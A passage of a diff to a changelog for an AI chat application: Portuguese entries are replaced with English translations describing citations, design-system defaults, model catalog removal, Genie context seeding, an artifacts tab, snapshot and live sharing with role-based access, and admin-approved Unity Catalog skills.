-  anexos de texto, incluindo as notas do apresentador de um .pptx, e resultados de ferramentas). Uma data que aparece
-  apenas dentro de uma imagem anexada não conta como evidência: a marca de incerteza e o motivo continuam
-  aparecendo, mas sem a linha "Revisar em". A leitura de imagens fica para a 2.1.
-- **Fontes, citações numeradas e valores provisórios no chat (cliente).** A resposta ganha uma faixa de fontes
-  acima do texto (cartões numerados, na ordem em que foram citadas; as consultadas e não citadas ficam atrás de
-  "+N consultadas", e sem nenhuma citação os cartões aparecem sem número). No texto, cada citação vira um chip
-  numérico e cada valor provisório ganha sublinhado pontilhado. Chip, cartão e valor abrem um popover acessível
-  (botão com `aria-expanded`/`aria-controls`; Enter ou Espaço abre, Esc fecha e devolve o foco, Tab entra nos
-  links; o mouse abre depois de ~150 ms e mantém aberto sobre o popover). O bloco `uncertainty` aparece como
-  cartão de confiança com medidor de 3 passos, sem botão de aviso. Durante o streaming, marcadores incompletos
-  ficam ocultos e ids desconhecidos não geram chip; mensagens antigas com `{{cite:n}}` e sem fontes continuam
-  legíveis. Copiar, ouvir e exportar em PDF usam o texto sem marcadores (o valor provisório permanece).
-  Nada faz requisição externa: sem favicons, sem prefetch; o link de uma página web só abre ao clicar, com
-  `rel="noopener noreferrer"` e `referrerpolicy="no-referrer"`. Textos em en, pt-BR e es.
-- **Vários design systems globais e um padrão escolhido pelo admin.** Quem é administrador pode compartilhar quantos design
-  systems quiser com todos e marcar um deles (a estrela na barra do design system, só para os globais) como o padrão de
-  quem ainda não escolheu um; a escolha da própria pessoa sempre vale. O padrão fica em `app_settings`
-  (`default_deck_template_id`), é auditado (`template.default`) e só o admin altera (403 para os demais, 400 se não for um
-  design system global). Se o padrão é excluído ou volta a ser pessoal, deixa de valer e todos caem no primeiro global,
-  sem ficar sem design system. Em Configurações, a etiqueta dos globais passa a dizer "Compartilhado com todos" (antes
-  "Padrão da organização", que não fazia sentido com vários) e o padrão aparece como "Padrão dos usuários".
+- **Review date and attached images.** The server can only check dates that are in text (your message, text
+  attachments, including a .pptx's speaker notes, and tool results). A date that appears only inside an attached
+  image does not count as evidence: the uncertainty mark and the reason still appear, but without the "Revisar em"
+  line. Image reading is left for 2.1.
+- **Sources, numbered citations and provisional values in the chat (client).** The response gets a sources strip
+  above the text (numbered cards, in the order they were cited; those consulted but not cited go behind
+  "+N consultadas", and with no citation at all the cards appear unnumbered). In the text, each citation becomes a
+  numeric chip and each provisional value gets a dotted underline. Chip, card and value open an accessible popover
+  (button with `aria-expanded`/`aria-controls`; Enter or Space opens, Esc closes and returns focus, Tab enters the
+  links; the mouse opens after ~150 ms and keeps it open over the popover). The `uncertainty` block appears as a
+  confidence card with a 3-step meter, without a warning button. During streaming, incomplete markers
+  stay hidden and unknown ids produce no chip; old messages with `{{cite:n}}` and no sources remain
+  readable. Copy, listen and PDF export use the text without markers (the provisional value remains).
+  Nothing makes an external request: no favicons, no prefetch; a web page's link only opens on click, with
+  `rel="noopener noreferrer"` and `referrerpolicy="no-referrer"`. Texts in en, pt-BR and es.
+- **Several global design systems and a default chosen by the admin.** An administrator can share as many design
+  systems as they like with everyone and mark one of them (the star in the design system bar, only for global ones) as the default for
+  anyone who has not yet chosen one; the person's own choice always wins. The default is stored in `app_settings`
+  (`default_deck_template_id`), is audited (`template.default`) and only the admin changes it (403 for everyone else, 400 if it is not a global
+  design system). If the default is deleted or becomes personal again, it stops applying and everyone falls back to the first global one,
+  never being left without a design system. In Settings, the label for global ones now says "Compartilhado com todos" (previously
+  "Padrão da organização", which made no sense with several) and the default appears as "Padrão dos usuários".
 
-- **O dono de um design system global continua podendo editá-lo.** Quem criou um design system compartilhado com todos (e
-  não é mais administrador) agora edita logos, ativos e o próprio design system, e pode excluí-lo: a lista, as consultas e
-  as políticas de linha do banco (migração `0024_ds_owner_edits_global`) seguem a mesma regra, dono ou administrador. Só
-  administrador troca o escopo de um design system.
-- **Padrão sem estado velho.** Atribuir o padrão e tornar o design system pessoal (ou excluí-lo) ao mesmo tempo não deixa
-  mais um padrão fantasma que voltava a valer ao compartilhar de novo: as duas operações se serializam na linha do design
-  system.
+- **The owner of a global design system can still edit it.** Whoever created a design system shared with everyone (and
+  is no longer an administrator) now edits logos, assets and the design system itself, and can delete it: the list, the queries and
+  the database row policies (migration `0024_ds_owner_edits_global`) follow the same rule, owner or administrator. Only an
+  administrator changes a design system's scope.
+- **Default without stale state.** Assigning the default and making the design system personal (or deleting it) at the same time no longer
+  leaves a phantom default that took effect again on re-sharing: the two operations serialize on the design system
+  row.
 
-- **Excluir o design system padrão sempre limpa e audita o padrão, e atribuir × excluir não dá mais deadlock.** Antes, só a
-  exclusão feita por um administrador limpava o padrão; agora a do dono (não administrador) de um design system global
-  também limpa e registra a auditoria. Atribuir, tornar pessoal e excluir seguem uma única ordem de bloqueio (primeiro a
-  linha de `app_settings`, depois a do design system), então operações simultâneas se serializam em vez de falhar com 500.
-- **Administradores podem remover modelos do catálogo (item 9).** No painel de um modelo, em Configurações → Modelos, o botão
-  "Remover" abre uma confirmação que diz o que acontece: um modelo adicionado pelo administrador é excluído; um modelo nativo
-  (curado) não pode ser excluído, então fica oculto e reaparece em "Modelos removidos", de onde "Restaurar" o devolve à lista de
-  modelos que se pode adicionar (sem reativá-lo). Os usuários deixam de ver o modelo na hora; chats, agentes e a preferência de
-  modelo que ainda citam o id continuam no modelo padrão do app, e o histórico de uso e os orçamentos não são alterados. As rotas
-  `DELETE /api/admin/model-endpoints/:id` e `POST /api/admin/model-endpoints/:id/restore` são só de administrador (403 para os
-  demais) e entram na trilha de auditoria (`model_endpoints.remove` / `model_endpoints.restore`). Migração `0019_model_removed`
-  (coluna `model_catalog_overrides.removed`, só DDL e idempotente; a reversão a remove).
+- **Deleting the default design system always clears and audits the default, and assign × delete no longer deadlocks.** Previously, only
+  deletion by an administrator cleared the default; now the owner's deletion (non-administrator) of a global design system
+  also clears it and records the audit. Assigning, making personal and deleting follow a single lock order (first the
+  `app_settings` row, then the design system's), so concurrent operations serialize instead of failing with a 500.
+- **Administrators can remove models from the catalog (item 9).** In a model's panel, under Settings → Models, the "Remover"
+  button opens a confirmation that says what happens: a model added by the administrator is deleted; a built-in (curated)
+  model cannot be deleted, so it is hidden and reappears under "Modelos removidos", from where "Restaurar" returns it to the list of
+  models that can be added (without re-enabling it). Users stop seeing the model immediately; chats, agents and the model
+  preference that still cite the id stay on the app's default model, and usage history and budgets are not changed. The routes
+  `DELETE /api/admin/model-endpoints/:id` and `POST /api/admin/model-endpoints/:id/restore` are administrator-only (403 for
+  everyone else) and enter the audit trail (`model_endpoints.remove` / `model_endpoints.restore`). Migration `0019_model_removed`
+  (column `model_catalog_overrides.removed`, DDL only and idempotent; the rollback removes it).
 
-- **Modelo removido nunca é oferecido nem enviado (rodada de correção).** Agentes agendados cujo modelo foi removido passam a rodar
-  no modelo padrão do app (como os chats), em vez de falhar com `model_not_allowed`; a edição de decks atualiza o catálogo antes
-  de resolver o modelo; e, se o administrador remover todos os padrões curados, o seletor cai para os curados restantes (geração
-  anterior), nunca para um id removido. Remover o último modelo de chat do catálogo é recusado (409 `last_model`).
+- **A removed model is never offered or sent (fix round).** Scheduled agents whose model was removed now run
+  on the app's default model (like chats), instead of failing with `model_not_allowed`; deck editing refreshes the catalog before
+  resolving the model; and, if the administrator removes all curated defaults, the picker falls back to the remaining curated ones (previous
+  generation), never to a removed id. Removing the last chat model from the catalog is refused (409 `last_model`).
 
-- **Remover o último modelo de chat é seguro mesmo com dois administradores ao mesmo tempo.** A verificação "o catálogo ainda
-  oferece um modelo de chat" agora roda dentro da própria transação da remoção, sob um lock consultivo transacional que
-  serializa as remoções: de duas remoções simultâneas dos dois últimos modelos, uma conclui e a outra recebe 409 `last_model`.
+- **Removing the last chat model is safe even with two administrators at the same time.** The check "o catálogo ainda
+  oferece um modelo de chat" now runs inside the removal's own transaction, under a transactional advisory lock that
+  serializes removals: of two simultaneous removals of the last two models, one completes and the other gets 409 `last_model`.
 
-- **Desativar um modelo também respeita o "último modelo de chat".** Desligar um modelo (PUT `enabled:false`) agora usa o mesmo lock
-  transacional e a mesma verificação de remover/ocultar: um desligamento simultâneo a uma remoção não deixa mais o seletor de chat
-  vazio (a segunda operação recebe 409 `last_model`). Os testes de concorrência desfazem tudo o que gravam, inclusive as linhas de auditoria.
-- **Índices da futura aba de artefatos e colunas do contexto Genie (migração `0020`).** Índices
-  `(user_email, updated_at DESC)` em apresentações, planilhas e documentos e `(user_email, created_at DESC)`
-  em imagens; `seed_chars` e `seed_source` em `chat_genie_conversations`, ainda sem uso.
-- **O Genie recebe o contexto do chat quando a conversa dele começa agora.** Quando o primeiro uso do Genie (ou do
-  Genie One) de uma pessoa, em um space, num chat que já usou o Genie, abre uma conversa nova, a pergunta segue
-  com um contexto curto (até 1.200 caracteres, mensagem total até 2.000, a pergunta sempre inteira e por último).
-  O contexto vem só do que a pessoa pode ver: os próprios pedidos e o texto visível das respostas; nunca o
-  resultado ou os argumentos de ferramentas, candidatos a gráfico, linhas das fontes, raciocínio, anexos nem os
-  pedidos de outros membros. Um resumo de compactação só é reaproveitado se foi feito sem payloads e sem pedidos
-  de outros membros; do contrário, uma chamada ao modelo auxiliar rápido (medida no taxímetro como `genie_seed`,
-  com o token de quem pergunta) escreve o contexto. O texto enviado fica na chamada da ferramenta
-  (`arguments.contextSeed`). Se o Genie recusar a pergunta com contexto, ela é reenviada uma vez sem ele; se o modelo
-  auxiliar falhar, vai a pergunta simples. O envio acontece uma vez por (chat, space, pessoa), nos três caminhos
-  de turno. `GENIE_CONTEXT_SEED=off` desliga o recurso.
-- **A primeira chamada reserva a conversa no banco, com um token, antes da chamada ao modelo auxiliar.** Duas
-  instâncias do app nunca enviam o contexto duas vezes: uma reserva só pode ser retomada depois do prazo máximo de uma
-  consulta ao Genie (5 min) mais uma margem de 1 min, só quem tem o token grava a conversa (a chamada que perdeu a
-  reserva responde sem contexto e não substitui a conversa da vencedora; a conversa Genie dela não é guardada) e,
-  se o banco falhar ao reservar ou ler, nenhum resumo é enviado e a pergunta simples segue. Uma falha terminal do
-  Genie One agora é erro (não um resultado); a pergunta só é reenviada sem o contexto quando o Genie devolve o tipo de
-  erro estruturado de tamanho ou contexto, nunca por texto.
-- Rodada final: a reserva é renovada antes de cada consulta ao Genie (a com contexto e a de reserva sem contexto), então
-  cada uma tem o prazo cheio; só o tipo de erro estruturado de tamanho ou contexto reenvia a pergunta (um 4xx sozinho,
-  como um 403, é um erro comum, perguntado uma vez); e uma reserva sem token deixou de existir: só quem tem o token a preenche.
-- **Aba Artefatos.** Todas as apresentações, planilhas, documentos e imagens dos seus chats e dos seus projetos num só lugar
-  (`#/artifacts`, entrada "Artefatos" na barra lateral), das mais recentes para as mais antigas, com filtro por tipo, busca
-  pelo título, "Meus" e "Projetos", "Carregar mais" e estados de carregando, vazio e erro. Abrir um artefato leva ao chat que o
-  criou e, para apresentação, planilha e documento, ao estúdio. O dono de um artefato é quem criou o chat de origem
-  (D83): para o resto, o artefato mostra "de <nome>" e não oferece apagar. Em en, pt-BR e es; teclado e leitor de tela cobertos.
-- **`GET /api/artifacts` e `DELETE /api/artifacts/:kind/:id`.** A lista usa um cursor por chave (data, tipo e id) e não
-  seleciona o conteúdo, só os metadados. Só o dono (quem criou o chat de origem) apaga, inclusive o artefato que outro membro
-  criou nesse chat (403 `not_owner` para quem só pode ler; 404 para o que não é seu). O arquivo de uma imagem sai do Volume depois da exclusão.
-- **Compartilhar conversas e artefatos como cópia (snapshot), parte do servidor (migração `0027_shares`).**
-  Quem criou uma conversa ou um artefato pode compartilhá-lo com pessoas ou grupos do workspace por uma
-  cópia congelada, sempre somente leitura, com link de 22 caracteres. Rotas: `POST /api/shares` (confirma as
-  fontes de dados com `acknowledgedSources`, validade de 1 a `sharing.maxExpiryDays`, padrão 30 dias),
-  `GET /api/shares/preview`, `GET /api/shares` (`direction=out|in`), `GET /api/shares/:token` (um único 404
-  para link inexistente, expirado, revogado, de quem não é destinatário ou com o modo desligado),
-  `PATCH` (validade) e `DELETE` (revogar, idempotente) só para o dono, lista, inclusão e remoção de
-  destinatários (só o dono mexe numa cópia; sair é sempre permitido), `POST /api/shares/:token/fork` ("Fazer
-  minha cópia": uma conversa nova do destinatário, com os próprios artefatos e sem os resultados brutos das
-  ferramentas) e `GET /api/shares/:token/images/:imageId` (só imagens que estão na cópia). Os resultados brutos
-  das ferramentas só entram quando o dono opta e a política é `sharing.toolPayloads = 'owner_choice'`, e nunca
-  os de outra pessoa; raciocínio, variantes antigas, contagem de linhas e links do workspace não entram. O
-  modo ao vivo continua desligado: criar com `mode: "live"` devolve 403 `sharing_disabled` (e 409
-  `use_project_membership` numa conversa de projeto); as políticas do banco para ele já existem, mas não
-  devolvem linhas. No banco: tabelas `shares` e `share_recipients`, funções em forma de conjunto
-  (ADR 0016), `aips_recipient_role_guard` (uma cópia só tem destinatários `view`), a trava de exclusão de artefatos
-  (só o dono da conversa apaga) que já vem da 0026, e a varredura de retenção apaga o compartilhamento 7 dias
-  depois de expirar ou ser revogado. Auditoria `share.*` (só contagens e tipos). Modelo de ameaças (TB10) em
-  EN, pt-BR e es.
-- **Compartilhar conversas e artefatos como cópia (snapshot) pela interface.** Um botão "Compartilhar" no
-  cabeçalho da conversa, nos cartões da aba Artefatos e nos estúdios de deck, planilha e documento abre o
-  diálogo de compartilhamento: o modo cópia (padrão, sempre somente leitura, com um ícone que explica cópia
-  versus ao vivo; "ao vivo" aparece desativado, "em breve"), a busca de pessoas e grupos, a validade (7, 30 ou
-  90 dias) e a lista de fontes de dados que precisa ser confirmada antes de compartilhar. Numa conversa com
-  mais de uma pessoa, o diálogo avisa que a cópia inclui quem enviou cada mensagem. O painel de gerenciamento
-  lista os compartilhamentos, adiciona e remove pessoas, muda a validade e revoga (só o dono).
-- **Abrir uma cópia recebida: `#/s/<token>`.** A visualização é somente leitura, mostra quem compartilhou e
-  quando expira, e oferece "Fazer minha cópia". Qualquer falha (link inexistente, expirado, revogado ou de quem
-  não é destinatário) mostra a mesma tela de "não está mais disponível".
-- **Aba Artefatos: "Compartilhados comigo" e "Compartilhados por mim".** Cada cartão mostra o modo e o seu
-  papel. Ao apagar um artefato, a confirmação conta as cópias de conversa compartilhadas que continuam com
-  ele (`GET /api/artifacts/:kind/:id/chat-snapshots`).
-- **Cartão de compartilhamento no painel de administração.** Lista os compartilhamentos ativos (só metadados:
-  tipo, modo, quem criou, datas e número de pessoas, nunca título, link ou conteúdo) e permite revogar
-  (`GET /api/admin/shares`, `DELETE /api/admin/shares/:id`, auditado como `share.revoke` com `by: admin`).
-- **Quem criou uma conversa de projeto vê e revoga a cópia que um gerente do projeto fez dela**, e só isso
-  (não muda validade nem pessoas).
-- **Migração `0029_share_owner_admin` (DDL, sem dados).** Duas políticas para o criador da conversa, duas
-  funções SECURITY DEFINER para o administrador (`aip_admin_list_shares`, `aip_admin_revoke_share`; não existe
-  política de admin em `shares`) e o `aips_share_guard` mais estreito. A política de auditoria
-  `aipa_share_audit_insert` ganha um único ramo: o criador da conversa registra só o próprio `share.revoke`
-  da cópia do gerente, nenhuma outra ação `share.*`. Rollback: `node scripts/migrate.mjs down --to 28`
-  desfaz só a 0029.
-- **Compartilhamento ao vivo de conversas e artefatos, lado do servidor (migração `0030_live_sharing`).**
-  Com `sharing.live` ligado pelo admin (continua desligado por padrão), quem criou uma conversa ou um
-  artefato pode compartilhá-la ao vivo com pessoas ou grupos nos papéis `view`, `edit` e `manage`
-  (`sharing.maxRole` limita todos eles, no banco e nas rotas). `view` lê; `edit` envia turnos novos
-  (`/api/chat`, `/continue`) e salva ou edita artefatos com IA, sempre com o token de quem faz, nas
-  linhas de custo dela; `manage` também reescreve a história (regenerar, editar prompt, variantes,
-  compactar), muda título, prompt de sistema, modelo e ferramentas, e inclui pessoas até `manage`. Só o
-  dono apaga a conversa ou o artefato. Quem tem `view` recebe `403 share_read_only` antes de o stream
-  abrir (chat, continue e regenerar), e quem não vê a conversa recebe 404. O banco impõe o mesmo: UPDATE
-  de rank 2 em `chat_sessions` e nas mensagens que a própria pessoa enviou, e uma lista de colunas por
-  rank no `aipj_session_guard` (edit: `updated_at`, `chart_candidates`; manage soma título, prompt,
-  modelo e ferramentas; só o criador muda `user_email`, `project_id`, `ephemeral`, `embedding`). Um
-  artefato compartilhado ao vivo exige a revisão base ao salvar (`428 revision_required`), e quem recebe
-  só o artefato o abre e edita sem acesso à conversa. "Fazer minha cópia" também vale no modo ao vivo
-  (monta a cópia sob o RLS de quem copia). Anexar a um projeto uma conversa com compartilhamento ao vivo
-  válido é `409 live_shared`. `GET /api/sessions/:id` traz `share`. `server/routeClassification.ts`
-  lista todas as rotas que chegam a uma conversa ou artefato, e um teste falha se uma rota nova não
-  estiver nela. Resíduo documentado: a trava de turno (`server/turnLock.ts`) vive só no processo.
-- **Compartilhamento ao vivo na interface (SH8).** O diálogo de compartilhar oferece "Ao vivo" quando o administrador liga
-  `sharing.live` (a prévia traz a política; sem ela, ao vivo fica desligado). A cópia (snapshot) continua o padrão e
-  continua só de leitura; ao vivo ganha um seletor de permissão por pessoa (ver, editar ou gerenciar), limitado ao
-  `maxRole` do administrador, e o ícone de informação explica as duas formas e o que cada papel pode fazer.
-  Um chat compartilhado ao vivo mostra o selo "Ao vivo · N", uma linha acima do campo de mensagem com o seu papel e quem
-  vê o que for consultado, "X está respondendo…" (leitura a cada 3 s enquanto a aba está visível, e as novas respostas
-  aparecem quando terminam), campo somente leitura para quem só pode ver, e edição do histórico, estilo, ferramentas e
-  modelo só a partir de gerenciar. Quem gerencia adiciona e remove pessoas (nunca acima do próprio papel, nunca o dono)
-  e só o dono apaga. A barra lateral ganha "Compartilhados comigo" (ao vivo e cópias), um link ao vivo abre o chat, e a
-  aba Artefatos abre também os artefatos compartilhados ao vivo. Mover para um projeto um chat com compartilhamento
-  ao vivo mostra o aviso e oferece revogar antes (409 `live_shared`). O cartão de compartilhamentos do administrador
-  ganha a chave "Compartilhamento ao vivo" (auditada; desligar fecha o acesso na hora, no banco).
-- **Chip de contexto no passo do Genie.** Quando a primeira pergunta de uma conversa do Genie levou o contexto do chat,
-  o passo mostra o tamanho e a origem (resumo do chat, resumo curto ou mensagens recentes). Os campos
-  `contextSeedSource` e `contextSeedChars` entram nos argumentos da chamada, ao lado de `contextSeed`.
-- Todos os códigos do SH7 (`share_read_only`, `live_shared`, `revision_required`, `turn_in_flight`, `artifact_read_only`)
-  têm texto claro em português, inglês e espanhol.
-- **Skills do Unity Catalog, lado do administrador.** Em Configurações > Skills, o administrador agora cadastra
-  origens (um schema `catalog.schema` do Unity Catalog ou uma pasta de volume), vê cada skill com o estado
-  (nova, liberada, mudou na origem), libera uma skill, revisa o diff quando a origem muda e remove a liberação.
-  Liberar copia o `SKILL.md` para o Lakebase com o sha256: o modelo nunca é guiado pela origem ao vivo, e uma
-  mudança na origem só vale depois que o administrador revisa e libera de novo. Só Markdown é lido (pasta
-  `scripts/` ignorada, corpo até 20.000 caracteres). A leitura usa a API de Arquivos com o token do próprio
-  administrador (o token do usuário não alcança a API de metadados de skills); etag e descrição vêm do service
-  principal quando a API responde, senão do frontmatter. Quando a API devolve 404, a aba diz que a prévia está
-  desligada ou o schema não existe, sem escolher um dos dois. Migração `0025_uc_skills`; auditoria
-  `uc_skills.sources`, `uc_skill.release|rerelease|unrelease|changed`. O bundle passa a pedir o escopo `files`
-  (cada usuário consente de novo uma vez). O lado do usuário (modos, menu `/`, roteador) vem em outra entrega.
-- **Skills do Unity Catalog, lado do usuário.** Em Configurações > Skills, cada usuário vê as skills que o administrador
-  liberou e se tem acesso a elas no Unity Catalog (ok, sem acesso ou não verificado), e escolhe o modo de cada uma:
-  **automática** (o roteador pode aplicá-la), **manual** (aparece em `/` e só roda quando você a escolhe; é o padrão de uma
-  skill recém-liberada) ou **desativada**. No compositor, um seletor altera o modo só naquele chat. O acesso é verificado a
-  cada uso com o token do próprio usuário (leitura do `SKILL.md` pela API de Arquivos; sem token ou sem resposta clara, a
-  skill não entra), com cache de até 5 minutos, e o texto que vai ao modelo é sempre a cópia aprovada pelo administrador.
-  Uma skill cujo `SKILL.md` traz `disable-model-invocation: true` nunca passa de manual. A resposta mostra qual skill do
-  Unity Catalog foi aplicada e a versão aprovada (sha256), registrada na mensagem. Mesmo comportamento nas três rotas de
-  turno (chat, continuar e regenerar). Migração `0028_uc_skill_prefs` (`user_skill_prefs`, `chat_sessions.skill_modes`,
+- **Disabling a model also respects the "último modelo de chat" rule.** Turning a model off (PUT `enabled:false`) now uses the same transactional lock
+  and the same check as remove/hide: a disable that happens at the same time as a removal no longer leaves the chat picker
+  empty (the second operation gets 409 `last_model`). The concurrency tests undo everything they write, including the audit rows.
+- **Indexes for the future artifacts tab and Genie context columns (migration `0020`).** Indexes
+  `(user_email, updated_at DESC)` on presentations, spreadsheets and documents and `(user_email, created_at DESC)`
+  on images; `seed_chars` and `seed_source` in `chat_genie_conversations`, not yet used.
+- **Genie receives the chat context when its conversation starts.** When a person's first use of Genie (or of
+  Genie One), in a space, in a chat that has already used Genie, opens a new conversation, the question goes
+  with a short context (up to 1,200 characters, total message up to 2,000, the question always whole and last).
+  The context comes only from what the person can see: their own requests and the visible text of the replies; never the
+  result or arguments of tools, chart candidates, source rows, reasoning, attachments or other
+  members' requests. A compaction summary is only reused if it was made without payloads and without other
+  members' requests; otherwise, a call to the fast auxiliary model (metered in the meter as `genie_seed`,
+  with the asker's token) writes the context. The text sent is kept in the tool call
+  (`arguments.contextSeed`). If Genie rejects the question with context, it is resent once without it; if the auxiliary
+  model fails, the plain question goes. It is sent once per (chat, space, person), on the three turn
+  paths. `GENIE_CONTEXT_SEED=off` turns the feature off.
+- **The first call reserves the conversation in the database, with a token, before the call to the auxiliary model.** Two
+  app instances never send the context twice: a reservation can only be taken over after the maximum time of a
+  Genie query (5 min) plus a 1 min margin, only the token holder writes the conversation (the call that lost the
+  reservation answers without context and does not replace the winner's conversation; its Genie conversation is not kept) and,
+  if the database fails to reserve or read, no summary is sent and the plain question goes ahead. A terminal failure of
+  Genie One is now an error (not a result); the question is only resent without the context when Genie returns the
+  structured size or context error type, never by text.
+- Final round: the reservation is renewed before each Genie query (the one with context and the reservation one without context), so
+  each has the full time limit; only the structured size or context error type resends the question (a bare 4xx,
+  such as a 403, is an ordinary error, asked once); and a reservation without a token no longer exists: only the token holder fills it.
+- **Artifacts tab.** All presentations, spreadsheets, documents and images from your chats and your projects in one place
+  (`#/artifacts`, "Artefatos" entry in the sidebar), newest to oldest, with a type filter, title
+  search, "Meus" and "Projetos", "Carregar mais" and loading, empty and error states. Opening an artifact leads to the chat that
+  created it and, for presentation, spreadsheet and document, to the studio. An artifact's owner is whoever created the source chat
+  (D83): for everyone else, the artifact shows "de <nome>" and offers no delete. In en, pt-BR and es; keyboard and screen reader covered.
+- **`GET /api/artifacts` and `DELETE /api/artifacts/:kind/:id`.** The list uses a keyset cursor (date, type and id) and does not
+  select the content, only metadata. Only the owner (who created the source chat) deletes, including an artifact another member
+  created in that chat (403 `not_owner` for someone who can only read; 404 for what is not yours). An image's file leaves the Volume after deletion.
+- **Share conversations and artifacts as a copy (snapshot), server side (migration `0027_shares`).**
+  Whoever created a conversation or an artifact can share it with people or groups in the workspace
+  as a frozen copy, always read-only, with a 22-character link. Routes: `POST /api/shares` (confirms
+  the data sources with `acknowledgedSources`, expiry from 1 to `sharing.maxExpiryDays`, default
+  30 days), `GET /api/shares/preview`, `GET /api/shares` (`direction=out|in`),
+  `GET /api/shares/:token` (a single 404 for a link that does not exist, is expired, is revoked,
+  belongs to someone who is not a recipient, or with the mode off), `PATCH` (expiry) and `DELETE`
+  (revoke, idempotent) for the owner only, list, add and remove recipients (only the owner changes a
+  copy; leaving is always allowed), `POST /api/shares/:token/fork` ("Fazer
+  minha cópia": a new
+  conversation for the recipient, with their own artifacts and without the raw tool results) and
+  `GET /api/shares/:token/images/:imageId` (only images that are in the copy). Raw tool results are
+  only included when the owner opts in and the policy is `sharing.toolPayloads = 'owner_choice'`,
+  and never those of another person; reasoning, old variants, row counts and workspace links are not
+  included. Live mode stays off: creating with `mode: "live"` returns 403 `sharing_disabled` (and 409
+  `use_project_membership` on a project conversation); the database policies for it already exist,
+  but return no rows. In the database: tables `shares` and `share_recipients`, set-shaped functions
+  (ADR 0016), `aips_recipient_role_guard` (a copy only has `view` recipients), the artifact deletion
+  lock (only the conversation owner deletes) that already comes from 0026, and the retention sweep
+  deletes the share 7 days after it expires or is revoked. `share.*` audit (counts and types only).
+  Threat model (TB10) in EN, pt-BR and es.
+- **Share conversations and artifacts as a copy (snapshot) from the UI.** A "Compartilhar" button in the conversation
+  header, on the cards of the Artifacts tab, and in the deck, spreadsheet, and document studios opens the sharing
+  dialog: copy mode (the default, always read-only, with an icon explaining copy versus live; "ao vivo" appears
+  disabled, "em breve"), search for people and groups, the expiry (7, 30, or 90 days), and the list of data
+  sources that must be confirmed before sharing. In a conversation with more than one person, the dialog warns
+  that the copy includes who sent each message. The management panel lists the shares, adds and removes people,
+  changes the expiry, and revokes (owner only).
+- **Opening a received copy: `#/s/<token>`.** The view is read-only, shows who shared it and when it expires,
+  and offers "Fazer minha cópia". Any failure (nonexistent, expired, or revoked link, or one from someone who is not a
+  recipient) shows the same "não está mais disponível" screen.
+- **Artifacts tab: "Compartilhados comigo" and "Compartilhados por mim".** Each card shows the mode and your role. When deleting
+  an artifact, the confirmation counts the shared conversation copies that remain with it
+  (`GET /api/artifacts/:kind/:id/chat-snapshots`).
+- **Sharing card in the admin panel.** It lists the active shares (metadata only: type, mode, who created it,
+  dates, and number of people, never title, link, or content) and allows revoking
+  (`GET /api/admin/shares`, `DELETE /api/admin/shares/:id`, audited as `share.revoke` with `by: admin`).
+- **Whoever created a project conversation sees and revokes the copy a project manager made of it**, and only
+  that (does not change expiry or people).
+- **Migration `0029_share_owner_admin` (DDL, no data).** Two policies for the conversation creator, two
+  SECURITY DEFINER functions for the administrator (`aip_admin_list_shares`, `aip_admin_revoke_share`; there is
+  no admin policy on `shares`), and the narrower `aips_share_guard`. The audit policy
+  `aipa_share_audit_insert` gains a single branch: the conversation creator records only their own
+  `share.revoke` of the manager's copy, no other `share.*` action. Rollback:
+  `node scripts/migrate.mjs down --to 28` undoes only 0029.
+- **Live sharing of conversations and artifacts, server side (migration `0030_live_sharing`).**
+  With `sharing.live` turned on by the admin (still off by default), whoever created a conversation or an
+  artifact can share it live with people or groups in the roles `view`, `edit` and `manage`
+  (`sharing.maxRole` caps all of them, in the database and in the routes). `view` reads; `edit` sends new turns
+  (`/api/chat`, `/continue`) and saves or edits artifacts with AI, always with the token of whoever does it, on
+  their cost lines; `manage` also rewrites history (regenerate, edit prompt, variants,
+  compact), changes title, system prompt, model and tools, and adds people up to `manage`. Only the
+  owner deletes the conversation or artifact. Someone with `view` gets `403 share_read_only` before the stream
+  opens (chat, continue and regenerate), and someone who cannot see the conversation gets 404. The database enforces the same: UPDATE
+  of rank 2 on `chat_sessions` and on the messages the person sent themselves, and a per-rank column list in
+  `aipj_session_guard` (edit: `updated_at`, `chart_candidates`; manage adds title, prompt,
+  model and tools; only the creator changes `user_email`, `project_id`, `ephemeral`, `embedding`). A live-shared
+  artifact requires the base revision on save (`428 revision_required`), and someone who receives
+  only the artifact opens and edits it without access to the conversation. "Fazer minha cópia" also works in live mode
+  (it builds the copy under the copier's RLS). Attaching to a project a conversation with a valid live share
+  is `409 live_shared`. `GET /api/sessions/:id` carries `share`. `server/routeClassification.ts`
+  lists every route that reaches a conversation or artifact, and a test fails if a new route is not
+  in it. Documented residue: the turn lock (`server/turnLock.ts`) lives only in the process.
+- **Live sharing in the interface (SH8).** The share dialog offers "Ao vivo" when the administrator turns on
+  `sharing.live` (the preview carries the policy; without it, live is off). The copy (snapshot) remains the default and
+  remains read-only; live gets a per-person permission selector (view, edit or manage), capped at the administrator's
+  `maxRole`, and the info icon explains the two modes and what each role can do.
+  A live-shared chat shows the "Ao vivo · N" badge, a line above the message field with your role and who
+  sees what is queried, "X está respondendo…" (polling every 3 s while the tab is visible, and new replies
+  appear when they finish), a read-only field for people who can only view, and editing of history, style, tools and
+  model only from manage up. Managers add and remove people (never above their own role, never the owner)
+  and only the owner deletes. The sidebar gains "Compartilhados comigo" (live and copies), a live link opens the chat, and the
+  Artifacts tab also opens live-shared artifacts. Moving a chat with live sharing
+  to a project shows the warning and offers to revoke first (409 `live_shared`). The administrator's sharing card
+  gains the "Compartilhamento ao vivo" switch (audited; turning it off closes access immediately, in the database).
+- **Context chip on the Genie step.** When the first question of a Genie conversation carried the chat's context,
+  the step shows its size and origin (chat summary, short summary or recent messages). The fields
+  `contextSeedSource` and `contextSeedChars` are added to the call arguments, next to `contextSeed`.
+- All SH7 codes (`share_read_only`, `live_shared`, `revision_required`, `turn_in_flight`, `artifact_read_only`)
+  have clear text in Portuguese, English and Spanish.
+- **Unity Catalog skills, administrator side.** In Settings > Skills, the administrator now registers
+  sources (a Unity Catalog `catalog.schema` schema or a volume folder), sees each skill with its state
+  (new, released, changed at source), releases a skill, reviews the diff when the source changes and removes the release.
+  Releasing copies the `SKILL.md` to Lakebase with its sha256: the model is never guided by the live source, and a
+  change at the source only takes effect after the administrator reviews and releases again. Only Markdown is read (the `scripts/`
+  folder is ignored, body up to 20,000 characters). Reading uses the Files API with the administrator's own
+  token (the user's token does not reach the skills metadata API); etag and description come from the service
+  principal when the API answers, otherwise from the frontmatter. When the API returns 404, the tab says the preview
+  is off or the schema does not exist, without choosing one of the two. Migration `0025_uc_skills`; audit
+  `uc_skills.sources`, `uc_skill.release|rerelease|unrelease|changed`. The bundle now asks for the `files` scope
